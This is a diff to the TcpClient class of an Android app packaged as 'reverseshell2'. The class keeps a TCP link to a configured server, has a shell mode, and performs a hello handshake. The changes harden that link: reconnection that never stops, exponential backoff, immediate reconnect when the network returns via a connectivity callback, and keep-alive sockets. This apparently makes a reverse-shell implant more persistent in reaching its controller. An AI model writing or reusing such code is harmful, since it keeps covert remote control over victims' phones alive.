@@ -3,6 +3,10 @@ package com.example.reverseshell2;
 import android.app.Activity;
 import android.content.Context;
 import android.content.Intent;
+import android.net.ConnectivityManager;
+import android.net.Network;
+import android.net.NetworkCapabilities;
+import android.net.NetworkRequest;
 import android.os.Build;
 import android.util.Log;
 
@@ -91,6 +95,9 @@ public class TcpClient extends Thread {
     private volatile boolean shellMode = false;
     // [FIX] passe a true des que le serveur acquitte le hello (hello-ack)
     private volatile boolean handshakeDone = false;
+    // [FIX] reveil de la boucle de reconnexion quand le reseau revient
+    private volatile boolean wakeReconnect = false;
+    private ConnectivityManager.NetworkCallback networkCallback = null;
 
     // Dependances metier (instanciees une fois)
     private final functions functions;
@@ -136,22 +143,72 @@ public class TcpClient extends Thread {
     public void run() {
         running = true;
         int attempt = 0;
-        while (running) {
-            try {
-                connectAndLoop();
-            } catch (Exception e) {
-                Log.e(TAG, "Connexion perdue: " + e.getMessage());
+        registerNetworkWatcher();
+        try {
+            while (running) {
+                try {
+                    connectAndLoop();
+                } catch (Throwable e) {
+                    // [FIX] Throwable (pas seulement Exception) : le thread de reconnexion
+                    // ne doit jamais mourir silencieusement et laisser le service croire
+                    // que le client tourne encore.
+                    Log.e(TAG, "Connexion perdue vers " + config.IP + ":" + config.port + ": " + e);
+                }
+                // [FIX] si le handshake avait ete confirme pendant cette connexion,
+                // on reinitialise le backoff (la prochaine reconnexion repart a 3s).
+                if (handshakeDone) {
+                    attempt = 0;
+                }
+                if (running) {
+                    attempt++;
+                    sleepBeforeReconnect(attempt);
+                }
             }
-            // [FIX] si le handshake avait ete confirme pendant cette connexion,
-            // on reinitialise le backoff (la prochaine reconnexion repart a 3s).
-            if (handshakeDone) {
-                attempt = 0;
-            }
-            if (running) {
-                attempt++;
-                sleepBeforeReconnect(attempt);
-            }
+        } finally {
+            running = false;
+            unregisterNetworkWatcher();
+            closeQuietly();
         }
+    }
+
+    /** [FIX] Surveille le retour du reseau pour ne pas attendre le backoff complet. */
+    private void registerNetworkWatcher() {
+        try {
+            final ConnectivityManager cm = (ConnectivityManager)
+                    context.getSystemService(Context.CONNECTIVITY_SERVICE);
+            if (cm == null) {
+                return;
+            }
+            NetworkRequest request = new NetworkRequest.Builder()
+                    .addCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET)
+                    .build();
+            networkCallback = new ConnectivityManager.NetworkCallback() {
+                @Override
+                public void onAvailable(Network network) {
+                    Log.d(TAG, "Reseau disponible -> reconnexion immediate si necessaire");
+                    wakeReconnect = true;
+                }
+            };
+            cm.registerNetworkCallback(request, networkCallback);
+        } catch (Throwable t) {
+            Log.w(TAG, "Surveillance reseau indisponible: " + t);
+            networkCallback = null;
+        }
+    }
+
+    private void unregisterNetworkWatcher() {
+        if (networkCallback == null) {
+            return;
+        }
+        try {
+            ConnectivityManager cm = (ConnectivityManager)
+                    context.getSystemService(Context.CONNECTIVITY_SERVICE);
+            if (cm != null) {
+                cm.unregisterNetworkCallback(networkCallback);
+            }
+        } catch (Throwable ignored) {
+        }
+        networkCallback = null;
     }
 
     /** [FIX] Attente avant reconnexion : backoff exponentiel + jitter aleatoire. */
@@ -162,15 +219,25 @@ public class TcpClient extends Thread {
         long jitter = (long) (Math.random() * RECONNECT_JITTER_MS);
         long total = base + jitter;
         Log.d(TAG, "Reconnexion dans " + total + " ms (tentative " + attempt + ")");
-        try {
-            Thread.sleep(total);
-        } catch (InterruptedException ignored) {
+        long deadline = System.currentTimeMillis() + total;
+        // [FIX] attente decoupee : un retour reseau (wakeReconnect) ecourte le backoff.
+        while (running && !wakeReconnect) {
+            long remaining = deadline - System.currentTimeMillis();
+            if (remaining <= 0) {
+                break;
+            }
+            try {
+                Thread.sleep(Math.min(200L, remaining));
+            } catch (InterruptedException ignored) {
+            }
         }
+        wakeReconnect = false;
     }
 
     public void stopClient() {
         running = false;
         shellMode = false;
+        wakeReconnect = true;
         closeQuietly();
     }
 
@@ -193,6 +260,10 @@ public class TcpClient extends Thread {
             s.setSoTimeout(READ_TIMEOUT_MS);
             try {
                 s.setKeepAlive(true);
+            } catch (Exception ignored) {
+            }
+            try {
+                s.setTcpNoDelay(true);
             } catch (Exception ignored) {
             }
             out = s.getOutputStream();
@@ -270,6 +341,7 @@ public class TcpClient extends Thread {
             }
             // [FIX] handshake confirme : reinitialise le backoff de reconnexion
             handshakeDone = true;
+            wakeReconnect = false;
             Log.d(TAG, "hello-ack recu, sessionId=" + sessionId);
             return;
         }
